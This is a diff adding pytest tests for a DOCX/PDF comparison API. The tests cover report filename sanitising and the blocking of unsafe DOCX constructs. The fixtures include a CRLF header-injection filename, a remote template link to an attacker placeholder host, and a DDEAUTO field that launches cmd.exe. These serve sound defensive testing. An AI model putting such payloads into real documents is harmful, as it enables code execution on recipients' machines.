+        assert resp_mod_docx.json()["error_code"] == "MODIFIED_MUST_BE_PDF"
+
+    # 6. page_original specified on docx when converter unavailable -> 400 VISUAL_DIFF_UNSUPPORTED_FOR_DOCX
+    monkeypatch.setattr(
+        api_module,
+        "convert_docx_to_pdf",
+        lambda *a, **kw: DocxConversionResult(success=False, engine=None, warning="No converter."),
+    )
+    with TestClient(create_app()) as test_client:
+        resp_unavail = test_client.post(
+            "/api/visual-page",
+            files=_docx_and_pdf_files(docx_bytes, sample_contract_stamped_bytes),
+            data={"page_original": "1", "page_modified": "1", "dpi": "96"},
+        )
+        assert resp_unavail.status_code == 400
+        assert resp_unavail.json()["error_code"] == "VISUAL_DIFF_UNSUPPORTED_FOR_DOCX"
+
+    # 7. page_original specified on docx when converter succeeds -> 200 full 3-pane visual diff
+    monkeypatch.setattr(
+        api_module,
+        "convert_docx_to_pdf",
+        lambda *a, **kw: DocxConversionResult(
+            success=True,
+            engine="libreoffice",
+            pdf_bytes=sample_contract_original_bytes,
+        ),
+    )
+    with TestClient(create_app()) as test_client:
+        resp_tier1 = test_client.post(
+            "/api/visual-page",
+            files=_docx_and_pdf_files(docx_bytes, sample_contract_stamped_bytes),
+            data={"page_original": "2", "page_modified": "2", "dpi": "96"},
+        )
+        assert resp_tier1.status_code == 200, resp_tier1.text
+        vp_tier1 = VisualPageResult.model_validate(resp_tier1.json())
+        assert vp_tier1.page_original == 2
+        assert vp_tier1.page_modified == 2
+        assert vp_tier1.has_visual_diff is True
+        assert vp_tier1.original_png_b64 is not None
+        assert vp_tier1.modified_png_b64 is not None
+        assert vp_tier1.diff_png_b64 is not None
+
+
+def test_report_html_download_filename_strips_docx_extension(
+    make_digital_pdf: Any,
+) -> None:
+    docx_bytes = _build_test_docx(["Điều 1. Nội dung hợp đồng."])
+    pdf_bytes = make_digital_pdf(["Điều 1. Nội dung hợp đồng."])
+
+    with TestClient(create_app()) as test_client:
+        compare_resp = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(docx_bytes, pdf_bytes, orig_name="HopDong_2026.DOCX"),
+            data={"ocr_mode": "off", "visual_scope": "none", "docx_mode": "text_only"},
+        )
+        assert compare_resp.status_code == 200
+        html_resp = test_client.post("/api/report/html", json=compare_resp.json())
+
+    assert html_resp.status_code == 200
+    _assert_security_headers(html_resp)
+    content_disp = html_resp.headers.get("content-disposition", "")
+    assert content_disp == 'attachment; filename="pdf-diff-report-HopDong_2026.html"'
+    assert ".docx" not in content_disp.lower()
+
+
+def test_report_html_download_filename_vietnamese_nfd_and_rfc5987(
+    make_digital_pdf: Any,
+) -> None:
+    docx_bytes = _build_test_docx(["Điều 1. Nội dung hợp đồng dịch vụ."])
+    pdf_bytes = make_digital_pdf(["Điều 1. Nội dung hợp đồng dịch vụ."])
+    nfc_name = "2. Hợp đồng dịch vụ tổ chức sự kiện và tham quan YEP Miền Bắc 2.docx"
+    nfd_name = unicodedata.normalize("NFD", nfc_name)
+    assert unicodedata.is_normalized("NFD", nfd_name)
+    assert not unicodedata.is_normalized("NFC", nfd_name)
+
+    with TestClient(create_app()) as test_client:
+        compare_resp = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(docx_bytes, pdf_bytes, orig_name=nfd_name),
+            data={"ocr_mode": "off", "visual_scope": "none", "docx_mode": "text_only"},
+        )
+        assert compare_resp.status_code == 200
+        payload = compare_resp.json()
+        # Explicitly keep NFD in JSON payload to test /api/report/html normalization directly.
+        payload["metadata"]["original_filename"] = nfd_name
+        html_resp = test_client.post("/api/report/html", json=payload)
+
+        assert html_resp.status_code == 200
+        _assert_security_headers(html_resp)
+        content_disp = html_resp.headers.get("content-disposition", "")
+        assert content_disp.isascii()
+        assert "\r" not in content_disp and "\n" not in content_disp
+        assert "Ho_p_o_ng" not in content_disp
+        assert ".docx" not in content_disp.lower()
+        assert (
+            'attachment; filename="pdf-diff-report-2_Hop_dong_dich_vu_to_chuc_su_kien_va_tham_quan_YEP_Mien_Bac_2.html"; '
+            "filename*=UTF-8''"
+        ) in content_disp
+
+        encoded_utf8 = content_disp.split("filename*=UTF-8''", 1)[1]
+        decoded_utf8 = unquote(encoded_utf8, encoding="utf-8")
+        assert unicodedata.is_normalized("NFC", decoded_utf8)
+        assert (
+            decoded_utf8
+            == "pdf-diff-report-2. Hợp đồng dịch vụ tổ chức sự kiện và tham quan YEP Miền Bắc 2.html"
+        )
+
+        # Header injection, quotes, and RLO bidi control chars in Vietnamese filename must be neutralized.
+        payload["metadata"]["original_filename"] = (
+            'Điều khoản ĐẶC BIỆT "báo cáo"\r\nX-Injected: evil\u202e.docx'
+        )
+        inj_resp = test_client.post("/api/report/html", json=payload)
+        assert inj_resp.status_code == 200
+        inj_disp = inj_resp.headers.get("content-disposition", "")
+        assert inj_disp.isascii()
+        assert "\r" not in inj_disp and "\n" not in inj_disp
+        assert "x-injected" not in {k.lower() for k in inj_resp.headers.keys()}
+        assert 'filename="pdf-diff-report-Dieu_khoan_DAC_BIET_bao_cao_X-Injected_evil.html"' in inj_disp
+        assert "; filename*=UTF-8''" in inj_disp
+        decoded_inj = unquote(inj_disp.split("filename*=UTF-8''", 1)[1], encoding="utf-8")
+        assert decoded_inj.startswith("pdf-diff-report-Điều khoản ĐẶC BIỆT")
+        for forbidden in ('"', ";", ":", "\r", "\n", "\u202e", "/", "\\"):
+            assert forbidden not in decoded_inj
+
+
+def _build_unsafe_docx_payload(vector: str) -> bytes:
+    """Build realistic OOXML payloads triggering Phase-1 unsafe-conversion security flags."""
+    if vector == "attached_template":
+        doc_rels = (
+            f'<?xml version="1.0" encoding="UTF-8"?>'
+            f'<Relationships xmlns="{_REL_NS}">'
+            f'<Relationship Id="rIdSettings" '
+            f'Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/settings" '
+            f'Target="settings.xml"/>'
+            f"</Relationships>"
+        )
+        settings_xml = (
+            f'<?xml version="1.0" encoding="UTF-8"?>'
+            f'<w:settings xmlns:w="{_W_NS}" xmlns:r="{_R_NS}">'
+            f'<w:attachedTemplate r:id="rIdTpl"/>'
+            f"</w:settings>"
+        )
+        settings_rels = (
+            f'<?xml version="1.0" encoding="UTF-8"?>'
+            f'<Relationships xmlns="{_REL_NS}">'
+            f'<Relationship Id="rIdTpl" '
+            f'Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" '
+            f'Target="file://attacker.invalid/share/evil.dotm" TargetMode="External"/>'
+            f"</Relationships>"
+        )
+        return _build_test_docx(
+            ["Hợp đồng kiểm tra bảo mật."],
+            extra_parts={
+                "word/_rels/document.xml.rels": doc_rels,
+                "word/settings.xml": settings_xml,
+                "word/_rels/settings.xml.rels": settings_rels,
+            },
+        )
+    if vector == "ddeauto":
+        dde_xml = (
+            '<w:p>'
+            '<w:r><w:fldChar w:fldCharType="begin"/></w:r>'
+            '<w:r><w:instrText>DDEAUTO c:\\windows\\system32\\cmd.exe "/k calc"</w:instrText></w:r>'
+            '<w:r><w:fldChar w:fldCharType="end"/></w:r>'
+            "</w:p>"
+        )
+        return _build_test_docx(["Hợp đồng kiểm tra bảo mật."], extra_body_xml=dde_xml)
+    if vector == "altchunk":
+        doc_rels = (
+            f'<?xml version="1.0" encoding="UTF-8"?>'
+            f'<Relationships xmlns="{_REL_NS}">'
+            f'<Relationship Id="rIdChunk" '
+            f'Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/aFChunk" '
+            f'Target="chunk.html"/>'
+            f"</Relationships>"
+        )
+        return _build_test_docx(
+            ["Hợp đồng kiểm tra bảo mật."],
+            extra_body_xml='<w:altChunk r:id="rIdChunk"/>',
+            extra_parts={
+                "word/_rels/document.xml.rels": doc_rels,
+                "word/chunk.html": "<html><body>Embedded HTML chunk</body></html>",
+            },
+        )
+    raise ValueError(f"Unknown vector: {vector}")
+
+
+@pytest.mark.parametrize(
+    ("vector", "expected_keyword"),
+    [
+        ("attached_template", "attachedTemplate"),
+        ("ddeauto", "DDEAUTO"),
+        ("altchunk", "altChunk"),
+    ],
+)
+def test_api_blocks_phase2_conversion_for_unsafe_docx_constructs(
+    vector: str,
+    expected_keyword: str,
+    monkeypatch: pytest.MonkeyPatch,
+    make_digital_pdf: Any,
+) -> None:
+    unsafe_docx = _build_unsafe_docx_payload(vector)
+    pdf_bytes = make_digital_pdf(["Hợp đồng kiểm tra bảo mật."])
+
+    def _forbid_convert(*args: Any, **kwargs: Any) -> Any:
+        pytest.fail(f"convert_docx_to_pdf MUST NOT be called for unsafe DOCX vector '{vector}'")
+
+    monkeypatch.setattr(api_module, "convert_docx_to_pdf", _forbid_convert)
+
+    with TestClient(create_app()) as test_client:
+        # 1. POST /api/compare with docx_mode=auto skips Phase 2 and falls back to Tier-2 docx_vs_pdf.
+        resp_cmp = test_client.post(
+            "/api/compare",
+            files=_docx_and_pdf_files(unsafe_docx, pdf_bytes, orig_name=f"{vector}.docx"),
+            data={
+                "ocr_mode": "off",
+                "visual_scope": "none",
+                "docx_mode": "auto",
+            },
+        )
+        assert resp_cmp.status_code == 200, resp_cmp.text
+        _assert_security_headers(resp_cmp)
+        report = ComparisonReport.model_validate(resp_cmp.json())
+        assert report.metadata.comparison_mode == "docx_vs_pdf"
+        assert report.metadata.docx_converter_engine is None
+        assert report.verdict.value == "REVIEW_REQUIRED"
+        assert any(
+            "lý do bảo mật" in w and expected_keyword.lower() in w.lower()
+            for w in report.metadata.warnings
+        ), f"Expected security block warning for {vector}, got: {report.metadata.warnings}"
+
+        # 2. POST /api/visual-page with preview_only=false rejects conversion with 400 VISUAL_DIFF_UNSUPPORTED_FOR_DOCX.
+        resp_vis = test_client.post(
+            "/api/visual-page",
+            files=_docx_and_pdf_files(unsafe_docx, pdf_bytes, orig_name=f"{vector}.docx"),
+            data={
+                "page_original": "1",
+                "page_modified": "1",
+                "dpi": "96",
+                "preview_only": "false",
+            },
+        )
+        assert resp_vis.status_code == 400, resp_vis.text
+        _assert_security_headers(resp_vis)
+        body_vis = resp_vis.json()
+        assert body_vis["error_code"] == "VISUAL_DIFF_UNSUPPORTED_FOR_DOCX"
+        assert "preview_only=true" in body_vis["detail"]
+        assert expected_keyword.lower() in body_vis["detail"].lower()
+
+        # 3. POST /api/visual-page with preview_only=true still renders modified PDF safely without converter.
+        resp_prev = test_client.post(
+            "/api/visual-page",
+            files=_docx_and_pdf_files(unsafe_docx, pdf_bytes, orig_name=f"{vector}.docx"),
+            data={
+                "page_modified": "1",
+                "dpi": "72",
+                "preview_only": "true",
+            },
+        )
+        assert resp_prev.status_code == 200, resp_prev.text
+        vp = VisualPageResult.model_validate(resp_prev.json())
+        assert vp.page_original is None
+        assert vp.page_modified == 1
+        assert vp.modified_png_b64 is not None
